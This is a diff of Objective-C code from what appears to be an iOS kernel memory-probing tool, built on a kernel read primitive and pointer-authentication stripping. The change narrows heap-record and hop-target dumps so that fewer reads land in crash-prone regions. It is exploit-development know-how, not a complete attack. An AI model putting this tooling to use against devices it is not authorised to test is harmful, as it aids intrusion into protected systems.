@@ -2219,6 +2219,11 @@ typedef struct {
             if (((off - 0x1000) / 0x28) % 8 == 0)
                 [self routeBCrumb:[NSString stringWithFormat:
                     @"ROUTE-B %@ rec-chase +0x%03zx", tag, off]];
+            // beta135: first 8 records only (meta/slot + RECFIELD).
+            // beta95 decoded the record format; chain-0501/0512 captured
+            // the RECFIELD evidence (heapObj = 0x60-stride C structs with
+            // list pointers). 31x less exposure in the bomb zone.
+            if ((off - 0x1000) / 0x28 >= 8) continue;
             uint64_t meta = 0, slotObj = 0;
             [self routeBReadQword:winLo + off + 0x10 value:&meta];
             [self routeBReadQword:winLo + off + 0x20 value:&slotObj];
@@ -2463,19 +2468,10 @@ typedef struct {
                 [self emit:[NSString stringWithFormat:
                     @"ROUTE-B %@ hop-slot[%llu]=%@", tag,
                     (unsigned long long)hslot, KRWHex64(t)]];
-                // beta93: raw content dump. The targets are INTERIOR
-                // pointers (obj+4), so routeBCheckANEObject's +0/+0x18
-                // reads straddle adjacent qwords and the isa chain never
-                // resolved (beta92: 68 hops, zero name lines).
-                for (int i = 0; i < 8; i += 1) {
-                    uint64_t hw = 0;
-                    [self routeBReadQword:t + (uint64_t)i * 8 value:&hw];
-                    if (hw)
-                        [self emit:[NSString stringWithFormat:
-                            @"ROUTE-B %@ hop[%lu] +%02zx=%@", tag,
-                            (unsigned long)hopDumped, (size_t)i * 8,
-                            KRWHex64(hw)]];
-                }
+                // beta135: raw content dump REMOVED again (beta110 proved
+                // it: the hop-target reads are the freeze zone; the string
+                // heap evidence is on media -- chain-0250 "3NVMController",
+                // code words elsewhere). 576 reads saved.
                 // beta117: hop checkANEObject REMOVED (beta92: 68 hops,
                 // zero names -- proven exhausted; the isa walks are
                 // reads+malloc in the bomb zone).
@@ -2507,15 +2503,7 @@ typedef struct {
                     @"ROUTE-B %@ hop-val[%lu] rec=%@ val=%@", tag,
                     (unsigned long)hopDumped, KRWHex64(t),
                     KRWHex64(val)]];
-                for (int i = 0; i < 8; i += 1) {
-                    uint64_t hw = 0;
-                    [self routeBReadQword:val + (uint64_t)i * 8 value:&hw];
-                    if (hw)
-                        [self emit:[NSString stringWithFormat:
-                            @"ROUTE-B %@ hop[%lu] +%02zx=%@", tag,
-                            (unsigned long)hopDumped, (size_t)i * 8,
-                            KRWHex64(hw)]];
-                }
+                // beta135: content dump REMOVED (same as above).
                 // beta117: checkANEObject removed (same as above).
             }
             [self routeBCrumb:[NSString stringWithFormat:
@@ -2984,7 +2972,9 @@ typedef struct {
             NSMutableSet<NSNumber *> *valSeen = [NSMutableSet set];
             NSUInteger valDumped = 0;
             for (size_t off = 0x600; off <= 0x800; off += 0x20) {
-                if (valDumped >= 20) break;
+                // beta135: cap 20 -> 6 (string heap decoded; 6 vals prove
+                // the band).
+                if (valDumped >= 6) break;
                 uint64_t raw = 0;
                 [self routeBReadQword:cobj + off + 0x10 value:&raw];
                 uint64_t val = RouteBStripPAC(raw);
